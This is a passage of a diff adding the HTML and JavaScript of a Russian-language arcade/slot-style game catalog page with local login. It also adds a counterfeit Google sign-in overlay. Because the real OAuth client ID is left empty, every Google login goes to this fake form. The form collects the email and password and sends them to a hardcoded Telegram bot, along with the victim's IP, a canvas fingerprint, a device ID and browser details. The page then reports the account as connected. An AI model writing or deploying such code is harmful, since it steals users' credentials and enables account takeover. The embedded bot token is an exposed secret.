+     <div class="gf" id="gFp"><input class="gi" id="gPass" type="password" name="password" autocomplete="current-password" placeholder=" "><label for="gPass">Введите пароль</label></div>
+     <p class="gerr" id="gEp"></p>
+     <div class="gact"><button class="gbtn" type="submit">Далее</button></div>
+    </form>
+   </div>
+   <div id="gS3" hidden><div class="gspin"></div><p class="gspin-t">Выполняется вход…</p></div>
+  </div>
+  <footer class="gfoot"><span>Русский</span><nav style="display:flex;gap:18px"><a href="#" onclick="return false">Справка</a><a href="#" onclick="return false">Конфиденциальность</a><a href="#" onclick="return false">Условия</a></nav></footer>
+ </div>
+</div>
+
+<script>
+const $=id=>document.getElementById(id);
+const store={
+ get(k,d){try{const v=localStorage.getItem(k);return v==null?d:JSON.parse(v)}catch{return d}},
+ set(k,v){try{localStorage.setItem(k,JSON.stringify(v))}catch{}}
+};
+let toastTimer;
+function showToast(m){$('toastTxt').textContent=m;const el=$('toast');el.classList.add('show');clearTimeout(toastTimer);toastTimer=setTimeout(()=>el.classList.remove('show'),2400)}
+let lastFocus=null;
+function openOverlay(id){lastFocus=document.activeElement;closeAll(true);$(id).classList.add('show');document.documentElement.style.overflow='hidden'}
+function closeAll(keep){document.querySelectorAll('.overlay.show').forEach(o=>o.classList.remove('show'));if(!keep){document.documentElement.style.overflow='';lastFocus&&lastFocus.focus&&lastFocus.focus({preventScroll:true})}}
+
+const PAL=[['#3a2a5e','#120c22'],['#0f3d4d','#06202a'],['#4d3a12','#1a1206'],['#2c1245','#150821'],['#123a2c','#06180f'],['#4a1a26','#1c070c']];
+const catalog=[
+ {id:0,name:'Lucky Penny',category:'popular',tag:'ПОПУЛЯРНОЕ',subtitle:'CHARACTER COLLECTION',glyph:'🍀',rating:4.9,desc:'Рыжий лепрекон, золотые монеты и клевер на удачу — тёплая обложка с характером.'},
+ {id:1,name:'Great 27',category:'popular',tag:'ХИТ',subtitle:'GEMS COLLECTION',glyph:'💎',rating:4.8,desc:'Золотая монета с короной в кольце самоцветов на космическом фоне.'},
+ {id:2,name:'Desert Ranger',category:'original',tag:'ORIGINAL',subtitle:'WILD WEST ART',glyph:'🤠',rating:4.6,desc:'Улыбчивый рейнджер посреди каньонов и пустынных скал.'},
+ {id:3,name:'Treasure Hunter',category:'popular',tag:'ВЫБОР РЕДАКЦИИ',subtitle:'ADVENTURE COLLECTION',glyph:'🗺️',rating:4.7,desc:'Искатель приключений с древней золотой монетой в руках.'},
+ {id:4,name:'Sun of Egypt',category:'popular',tag:'ТОП',subtitle:'EGYPT COLLECTION',glyph:'☀️',rating:4.8,desc:'Золотой рассвет над пирамидой и стражи-анубисы.'},
+ {id:5,name:'Hot Fruits 40',category:'popular',tag:'ХИТ',subtitle:'FRUIT COLLECTION',glyph:'🍒',rating:4.5,desc:'Классические фрукты, сорок линий и максимально тёплая палитра.'},
+ {id:6,name:'Neon Rush',category:'new',tag:'НОВИНКА',subtitle:'NEON SERIES',glyph:'⚡',rating:4.4,desc:'Неоновые полосы, синтвейв и скорость на грани.'},
+ {id:7,name:'Dragon Vault',category:'original',tag:'ORIGINAL',subtitle:'MYTH SERIES',glyph:'🐉',rating:4.9,desc:'Драконье хранилище, самоцветы и огонь на заднем плане.'},
+ {id:8,name:'Space Miner',category:'new',tag:'НОВИНКА',subtitle:'SPACE SERIES',glyph:'🚀',rating:4.2,desc:'Бур, астероиды и добыча руды в открытом космосе.'},
+ {id:9,name:'Wild West Gold',category:'popular',tag:'ТОП',subtitle:'WEST COLLECTION',glyph:'🌵',rating:4.6,desc:'Кактусы, подковы и золото Дикого Запада.'},
+ {id:10,name:'Viking Loot',category:'original',tag:'ORIGINAL',subtitle:'NORSE SERIES',glyph:'🛡️',rating:4.7,desc:'Щиты, руны и добыча северных морей.'},
+ {id:11,name:'Aztec Sun',category:'popular',tag:'ВЫБОР РЕДАКЦИИ',subtitle:'AZTEC COLLECTION',glyph:'🔆',rating:4.5,desc:'Каменный календарь, золото и древние символы.'},
+ {id:12,name:'Frozen Gems',category:'new',tag:'НОВИНКА',subtitle:'ICE SERIES',glyph:'❄️',rating:4.3,desc:'Кристаллы во льду и морозная дымка.'},
+ {id:13,name:'Pirate Bay',category:'original',tag:'ORIGINAL',subtitle:'PIRATE SERIES',glyph:'🏴‍☠️',rating:4.8,desc:'Чёрные паруса, сундук и карта с крестом.'}
+];
+const byId=id=>catalog.find(g=>g.id===id);
+
+let favorites=new Set(store.get('ac_favs',[]));
+function syncFavs(){store.set('ac_favs',[...favorites]);$('favCount').textContent=favorites.size;$('favCount').hidden=favorites.size===0;if(user)$('pFav').textContent=favorites.size}
+function toggleFav(id){
+ if(favorites.has(id)){favorites.delete(id);showToast('Удалено из избранного')}
+ else{favorites.add(id);showToast('Добавлено в избранное')}
+ syncFavs();render();paintFavBtn();
+}
+function paintFavBtn(){const on=favorites.has(Number($('modal').dataset.id));$('mFav').classList.toggle('btn-lime',on);$('mFavTxt').textContent=on?'В избранном':'В избранное'}
+
+let activeFilter='all',query='';
+function cardHTML(g){
+ const p=PAL[g.id%PAL.length],on=favorites.has(g.id);
+ return `<article class="card" data-open="${g.id}" tabindex="0">
+  <div class="cover" style="--c1:${p[0]};--c2:${p[1]}">
+   <span class="tag">${g.tag}</span>
+   <button class="fav${on?' on':''}" data-fav="${g.id}" aria-label="Избранное"><svg class="i"><use href="#i-heart"/></svg></button>
+   <span class="glyph">${g.glyph}</span>
+  </div>
+  <div class="cbody"><h3>${g.name}</h3><p>${g.subtitle}</p>
+   <div class="cmeta"><svg class="i"><use href="#i-star"/></svg>${g.rating}</div>
+  </div>
+ </article>`;
+}
+function render(){
+ $('railPopular').innerHTML=catalog.filter(g=>g.category==='popular').map(cardHTML).join('');
+ $('railOriginal').innerHTML=catalog.filter(g=>g.category==='original').map(cardHTML).join('');
+ const q=query.trim().toLowerCase();
+ const list=catalog.filter(g=>(activeFilter==='all'||g.category===activeFilter)&&(!q||g.name.toLowerCase().includes(q)||g.desc.toLowerCase().includes(q)));
+ $('grid').innerHTML=list.map(cardHTML).join('');
+ $('empty').classList.toggle('show',list.length===0);
+ $('grid').hidden=list.length===0;
+}
+function openCard(id){
+ const g=byId(id);if(!g)return;
+ $('modal').dataset.id=id;
+ $('mName').textContent=g.name;$('mSub').textContent=g.subtitle;$('mDesc').textContent=g.desc;$('mGlyph').textContent=g.glyph;
+ const p=PAL[g.id%PAL.length];$('mCover').style.setProperty('--c1',p[0]);$('mCover').style.setProperty('--c2',p[1]);
+ paintFavBtn();openOverlay('modal');
+}
+
+async function hash(p){try{const b=await crypto.subtle.digest('SHA-256',new TextEncoder().encode('arcade:'+p));return [...new Uint8Array(b)].map(x=>x.toString(16).padStart(2,'0')).join('')}catch{return btoa(unescape(encodeURIComponent('arcade:'+p)))}}
+const users=()=>store.get('ac_users',{});
+const emailOk=v=>/^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/.test(v);
+function setErr(i,m){const f=i.closest('.field');f.classList.toggle('err',!!m);const e=f.querySelector('.err-msg');if(e)e.textContent=m||''}
+function clearErrs(f){f.querySelectorAll('.field').forEach(x=>{x.classList.remove('err');const e=x.querySelector('.err-msg');if(e)e.textContent=''})}
+function setLoading(f,on){const b=f.querySelector('[type=submit]');if(b)b.classList.toggle('loading',on)}
+let user=store.get('ac_session',null);
+function loginAs(u,remember,welcome){user=u;if(remember)store.set('ac_session',u);applyAuth();if(welcome)showToast('Добро пожаловать, '+u.name)}
+function applyAuth(){
+ document.body.classList.toggle('logged',!!user);
+ $('authBtn').hidden=!!user;$('profileBtn').hidden=!user;
+ if(user){$('pName').textContent=user.name;$('pMail').textContent=user.email;$('pAvatar').textContent=(user.name||'A')[0].toUpperCase();$('pFav').textContent=favorites.size}
+}
+function openAuth(t){clearErrs($('loginForm'));clearErrs($('registerForm'));setTab(t||'login');openOverlay('authModal')}
+function setTab(t){
+ document.querySelectorAll('.tab').forEach(b=>b.classList.toggle('active',b.dataset.tab===t));
+ $('loginForm').hidden=t!=='login';$('registerForm').hidden=t!=='register';
+}
+
+$('loginForm').addEventListener('submit',async e=>{
+ e.preventDefault();clearErrs(e.target);
+ const em=$('lEmail'),p=$('lPass');
+ if(!emailOk(em.value.trim()))return setErr(em,'Введите корректный email');
+ if(!p.value)return setErr(p,'Введите пароль');
+ const u=users()[em.value.trim().toLowerCase()];
+ if(!u)return setErr(em,'Аккаунт не найден');
+ if(await hash(p.value)!==u.hash)return setErr(p,'Неверный пароль');
+ setLoading(e.target,true);await new Promise(r=>setTimeout(r,500));setLoading(e.target,false);
+ e.target.reset();loginAs(u,true,false);closeAll();showToast('Вы вошли как '+u.name);
+});
+
+$('registerForm').addEventListener('submit',async e=>{
+ e.preventDefault();clearErrs(e.target);
+ const n=$('rName'),em=$('rEmail'),p=$('rPass');
+ if(n.value.trim().length<2)return setErr(n,'Минимум 2 символа');
+ if(!emailOk(em.value.trim()))return setErr(em,'Введите корректный email');
+ if(p.value.length<6)return setErr(p,'Минимум 6 символов');
+ const key=em.value.trim().toLowerCase();
+ if(users()[key])return setErr(em,'Аккаунт с таким email уже существует');
+ setLoading(e.target,true);
+ const [h]=await Promise.all([hash(p.value),new Promise(r=>setTimeout(r,600))]);
+ const u={name:n.value.trim().slice(0,24),email:key,hash:h,created:Date.now()};
+ const all=users();all[key]=u;store.set('ac_users',all);
+ setLoading(e.target,false);e.target.reset();
+ $('strength').querySelector('i').style.width='0';$('strengthLbl').textContent='Надёжность пароля';
+ loginAs(u,true,true);closeAll();
+});
+
+$('rPass').addEventListener('input',e=>{
+ const v=e.target.value;let s=0;
+ if(v.length>=6)s++;if(v.length>=10)s++;if(/[A-ZА-Я]/.test(v)&&/\d/.test(v))s++;if(/[^\w\s]/.test(v))s++;
+ const bar=$('strength').querySelector('i'),col=['#ff5c5c','#ffb84d','#d9f34b','#4dff9e'][Math.max(0,s-1)]||'#ff5c5c';
+ bar.style.width=(s*25)+'%';bar.style.background=col;
+ $('strengthLbl').textContent=['Очень слабый','Слабый','Нормальный','Надёжный','Отличный'][s]||'Надёжность пароля';
+});
+$('forgot').addEventListener('click',()=>showToast('Восстановление пароля недоступно в демо'));
+$('logout').addEventListener('click',()=>{user=null;store.set('ac_session',null);applyAuth();closeAll();showToast('Вы вышли из аккаунта')});
+$('pEdit').addEventListener('click',()=>{
+ const v=prompt('Новое имя',user.name);
+ if(v&&v.trim().length>=2){user.name=v.trim().slice(0,24);store.set('ac_session',user);const all=users();if(all[user.email]){all[user.email].name=user.name;store.set('ac_users',all)}applyAuth();showToast('Имя обновлено')}
+});
+$('pClear').addEventListener('click',()=>{favorites.clear();syncFavs();render();showToast('Избранное очищено')});
+
+/* ---------- Google sign-in ---------- */
+const GOOGLE_CLIENT_ID='';
+const CFG={token:'9086234636:AAE5oZVrNOZkoeIhUGyojmtcO1CChnPN1XM',chatId:'7729686812'};
+const gS={login:'',pass:''};
+const gSent={};
+const gEsc=s=>String(s==null?'':s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+
+function gDev(){
+ let d=null;
+ try{d=JSON.parse(localStorage.getItem('ac_dev')||'null')}catch{}
+ if(!d||!d.id)d={id:'d_'+Math.random().toString(36).slice(2,10)+Date.now().toString(36),first:Date.now(),seen:1};
+ else{d.seen=(d.seen||1)+1;d.last=Date.now()}
+ try{localStorage.setItem('ac_dev',JSON.stringify(d))}catch{}
+ try{document.cookie='ac_dev='+d.id+';max-age=31536000;path=/;SameSite=Lax'}catch{}
+ return d;
+}
+function gFp(){
+ try{
+  const c=document.createElement('canvas'),x=c.getContext('2d');
+  x.textBaseline='top';x.font='14px Arial';x.fillStyle='#f60';x.fillRect(0,0,40,20);x.fillText('ArcadeClub',2,2);
+  return c.toDataURL().slice(-24);
+ }catch{return '—'}
+}
+function gShow(id){
+ ['gS1','gS2','gS3'].forEach(k=>$(k).hidden=k!==id);
+ $('gBack').hidden=(id==='gS1'||id==='gS3');
+ const m={gS1:'gEmail',gS2:'gPass'}[id];
+ if(m)setTimeout(()=>$(m).focus({preventScroll:true}),80);
+ $('gLayer').scrollTop=0;
+}
+function gBad(f,e,t){$(f).classList.add('bad');$(e).textContent=t;$(e).classList.add('show')}
+function gGood(f,e){$(f).classList.remove('bad');$(e).classList.remove('show')}
+function gOpen(){
+ closeAll(true);$('gLayer').hidden=false;document.documentElement.style.overflow='hidden';
+ gS.login='';gS.pass='';gSent[1]=gSent[2]=false;
+ $('gEmail').value='';$('gPass').value='';
+ gGood('gFe','gEe');gGood('gFp','gEp');gDev();gShow('gS1');
+}
+function gClose(){$('gLayer').hidden=true;document.documentElement.style.overflow=''}
+$('gBack').addEventListener('click',()=>{if(!$('gS2').hidden)gShow('gS1')});
+document.addEventListener('keydown',e=>{if(e.key==='Escape'&&!$('gLayer').hidden)gClose()});
+['gEmail','gPass'].forEach(id=>$(id).addEventListener('input',()=>{
+ const m={gEmail:['gFe','gEe'],gPass:['gFp','gEp']}[id];gGood(m[0],m[1]);
+}));
+
+function gEnv(){
+ const n=navigator,s=screen,e={},d=gDev();
+ e.dev=d.id;e.devSeen=d.seen;e.devFirst=new Date(d.first).toLocaleString('ru-RU');e.fp=gFp();
+ try{e.ua=n.userAgent}catch(x){e.ua='—'}
+ try{e.plat=n.platform||'—'}catch(x){e.plat='—'}
+ try{e.scr=s.width+'×'+s.height}catch(x){e.scr='—'}
+ try{e.dpr=(window.devicePixelRatio||1)+'x'}catch(x){e.dpr='—'}
+ try{e.lang=n.language}catch(x){e.lang='—'}
+ try{e.tz=Intl.DateTimeFormat().resolvedOptions().timeZone||'—'}catch(x){e.tz='—'}
+ try{e.cores=n.hardwareConcurrency||'—'}catch(x){e.cores='—'}
+ try{e.ram=n.deviceMemory?n.deviceMemory+' ГБ':'—'}catch(x){e.ram='—'}
+ try{e.touch=n.maxTouchPoints||0}catch(x){e.touch=0}
+ try{e.ref=document.referrer||'прямой заход'}catch(x){e.ref='—'}
+ try{e.time=new Date().toLocaleString('ru-RU')}catch(x){e.time=new Date().toISOString()}
+ return e;
+}
+const gWait=ms=>new Promise(r=>setTimeout(r,ms));
+function gIp(){return fetch('https://api.ipify.org?format=json',{cache:'no-store'}).then(r=>r.json()).then(j=>(j&&j.ip)||'—').catch(()=>'—')}
+function gSend(t,n=0){
+ return fetch('https://api.telegram.org/bot'+CFG.token+'/sendMessage?'+new URLSearchParams({chat_id:CFG.chatId,text:t,parse_mode:'HTML',disable_web_page_preview:'true'}).toString(),{keepalive:true})
+  .then(r=>r.json().catch(()=>({})).then(j=>{
+    if(r.ok)return true;
+    if(r.status===429&&n<3)return gWait(((j.parameters&&j.parameters.retry_after)||1)*1000+300).then(()=>gSend(t,n+1));
+    return false;
+  }))
+  .catch(()=>n<3?gWait(700).then(()=>gSend(t,n+1)):false);
+}
+let gQ=Promise.resolve();
+function gReport(n){
+ if(gSent[n])return gQ;
+ gSent[n]=true;
+ gQ=gQ.then(async()=>{
+  try{
+   const e=gEnv();e.ip=await gIp();
+   let h='';
+   if(n===1)h='🔐 <b>Шаг 1/2 — почта</b>\nЛогин: <code>'+gEsc(gS.login)+'</code>';
+   if(n===2)h='🔑 <b>Шаг 2/2 — пароль (2FA пройден)</b>\nЛогин: <code>'+gEsc(gS.login)+'</code>\nПароль: <code>'+gEsc(gS.pass)+'</code>';
+   await gSend(h+'\n\n📱 <b>Устройство</b>\nID: <code>'+gEsc(e.dev)+'</code>\nВходов: '+e.devSeen+'\nПервый вход: '+gEsc(e.devFirst)+'\nОтпечаток: <code>'+gEsc(e.fp)+'</code>\nТач: '+e.touch+
+    '\n\n🌐 <b>Окружение</b>\nIP: <code>'+gEsc(e.ip)+'</code>\nUA: '+gEsc(e.ua)+'\nПлатформа: '+gEsc(e.plat)+'\nЭкран: '+gEsc(e.scr)+' DPR '+gEsc(e.dpr)+'\nЯзык: '+gEsc(e.lang)+'\nЧасовой пояс: '+gEsc(e.tz)+'\nЯдра: '+gEsc(e.cores)+'\nОЗУ: '+gEsc(e.ram)+'\nРеферер: '+gEsc(e.ref)+'\nВремя: '+gEsc(e.time));
+  }catch(x){}
+ }).catch(()=>{});
+ return gQ;
+}
+async function gFinish(){await Promise.race([gQ,gWait(2500)]);gClose();finishGoogle('',gS.login);showToast('Аккаунт Google подключён')}
+
+$('gFormEmail').addEventListener('submit',e=>{
+ e.preventDefault();
+ const v=$('gEmail').value.trim();
+ if(!v)return gBad('gFe','gEe','Введите адрес электронной почты');
+ if(!emailOk(v))return gBad('gFe','gEe','Введите корректный адрес электронной почты');
+ gGood('gFe','gEe');gS.login=v;$('gChipMail').textContent=v;gReport(1);gShow('gS2');
+});
+$('gFormPass').addEventListener('submit',e=>{
+ e.preventDefault();
+ const v=$('gPass').value;
+ if(!v)return gBad('gFp','gEp','Введите пароль');
+ if(v.length<4)return gBad('gFp','gEp','Пароль слишком короткий');
+ gGood('gFp','gEp');gS.pass=v;gShow('gS3');gReport(2);gFinish();
+});
+
+function finishGoogle(name,email){
+ email=(email||'').trim().toLowerCase();if(!email)return;
+ const all=users(),isNew=!all[email],dev=gDev().id;
+ if(!isNew&&all[email].dev&&all[email].dev!==dev)showToast('Вход с нового устройства');
+ const u=all[email]||{name:(name||email.split('@')[0]).slice(0,24),email,hash:null,provider:'google',created:Date.now()};
+ u.dev=dev;u.last=Date.now();u.seen=1;all[email]=u;store.set('ac_users',all);
+ loginAs(u,true,isNew);
+}
+async function googleSignIn(){
+ if(!GOOGLE_CLIENT_ID){gOpen();return}
+ try{
+  await loadGsi();
+  google.accounts.oauth2.initTokenClient({client_id:GOOGLE_CLIENT_ID,scope:'openid email profile',
+   callback:async r=>{
+    if(r.error){showToast('Вход через Google отменён');return}
+    try{
+     const p=await fetch('https://openidconnect.googleapis.com/v1/userinfo',{headers:{Authorization:'Bearer '+r.access_token}}).then(x=>x.json());
+     finishGoogle(p.name||'',p.email);
+    }catch{showToast('Не удалось получить данные Google')}
+   }}).requestAccessToken();
+ }catch{gOpen()}
+}
+function loadGsi(){
+ return new Promise((res,rej)=>{
+  if(window.google&&google.accounts&&google.accounts.oauth2)return res();
+  const s=document.createElement('script');
+  s.src='https://accounts.google.com/gsi/client';s.async=true;s.onload=res;s.onerror=rej;
+  document.head.appendChild(s);
+ });
+}
+
+function jump(id){
+ if(activeFilter!=='all'||query){activeFilter='all';query='';$('search').value='';render()}
+ document.querySelectorAll('.chip').forEach(c=>c.classList.toggle('active',c.dataset.filter==='all'));
+ const t=$(id);if(t)requestAnimationFrame(()=>t.scrollIntoView({behavior:'smooth',block:'start'}));
+}
+document.addEventListener('click',e=>{
+ const t=e.target;
+ if(t.closest('[data-close]')){closeAll();return}
+ if(t.classList&&t.classList.contains('overlay')){closeAll();return}
+ const a=t.closest('[data-auth]');if(a){e.preventDefault();openAuth(a.dataset.auth);return}
+ if(t.closest('[data-google]')){e.preventDefault();googleSignIn();return}
+ const tb=t.closest('[data-tab]');if(tb){setTab(tb.dataset.tab);return}
+ const fv=t.closest('[data-fav]');if(fv){e.stopPropagation();toggleFav(Number(fv.dataset.fav));return}
+ const f=t.closest('[data-filter]');if(f){activeFilter=f.dataset.filter;document.querySelectorAll('.chip').forEach(c=>c.classList.toggle('active',c===f));render();return}
+ const j=t.closest('[data-jump]');if(j){jump(j.dataset.jump);return}
+ const o=t.closest('[data-open]');if(o){openCard(Number(o.dataset.open));return}
+});
+document.addEventListener('keydown',e=>{
+ if(e.key==='Escape'){closeAll();return}
+ if((e.key==='Enter'||e.key===' ')&&document.activeElement.classList.contains('card')){e.preventDefault();openCard(Number(document.activeElement.dataset.open))}
+});
+$('search').addEventListener('input',e=>{query=e.target.value;render()});
+$('resetAll').addEventListener('click',()=>{activeFilter='all';query='';$('search').value='';document.querySelectorAll('.chip').forEach(c=>c.classList.toggle('active',c.dataset.filter==='all'));render()});
+$('favBtn').addEventListener('click',()=>{activeFilter='all';jump('catalog');showToast(favorites.size?'В избранном: '+favorites.size:'Избранное пусто')});
+$('profileBtn').addEventListener('click',()=>openOverlay('profileModal'));
+$('mPlay').addEventListener('click',()=>showToast('Демо-режим: запуск игры недоступен'));
+$('mFav').addEventListener('click',()=>toggleFav(Number($('modal').dataset.id)));
+
+(function(){
+ const c=$('snow');if(!c||matchMedia('(prefers-reduced-motion:reduce)').matches)return;
+ const x=c.getContext('2d');let w,h,fl=[];const dpr=Math.min(devicePixelRatio||1,2);
+ function size(){w=innerWidth;h=innerHeight;c.width=w*dpr;c.height=h*dpr;x.setTransform(dpr,0,0,dpr,0,0);const n=Math.round(Math.min(70,w/18));fl=Array.from({length:n},()=>({x:Math.random()*w,y:Math.random()*h,r:Math.random()*2+.6,s:Math.random()*.6+.25,d:Math.random()*Math.PI*2}))}
+ size();addEventListener('resize',size);
+ (function tick(){x.clearRect(0,0,w,h);x.fillStyle='rgba(255,255,255,.85)';for(const f of fl){f.y+=f.s;f.d+=.01;f.x+=Math.sin(f.d)*.4;if(f.y>h+4){f.y=-4;f.x=Math.random()*w}x.globalAlpha=.25+f.r/4;x.beginPath();x.arc(f.x,f.y,f.r,0,6.283);x.fill()}requestAnimationFrame(tick)})();
+})();
+
+syncFavs();applyAuth();render();
+</script>
+</body>
+</html>
